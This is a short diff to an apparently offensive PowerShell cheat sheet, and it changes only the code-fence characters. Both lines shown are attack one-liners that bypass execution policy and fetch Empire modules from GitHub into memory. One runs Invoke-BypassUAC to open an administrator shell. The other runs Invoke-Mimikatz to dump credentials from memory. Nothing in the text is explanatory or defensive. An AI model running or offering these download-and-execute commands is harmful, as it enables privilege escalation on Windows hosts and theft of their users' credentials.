@@ -1,7 +1,7 @@
 ###  Invoke-BypassUAC and start PowerShell prompt as Administrator [Or replace to run any other command]
-```
+'
 powershell.exe -exec bypass -C "IEX (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/EmpireProject/Empire/master/data/module_source/privesc/Invoke-BypassUAC.ps1');Invoke-BypassUAC -Command 'start powershell.exe'"
-```
+`
 ### Invoke-Mimikatz: Dump credentials from memory
 powershell.exe -exec bypass -C "IEX (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/EmpireProject/Empire/master/data/module_source/credentials/Invoke-Mimikatz.ps1');Invoke-Mimikatz -DumpCreds"
 
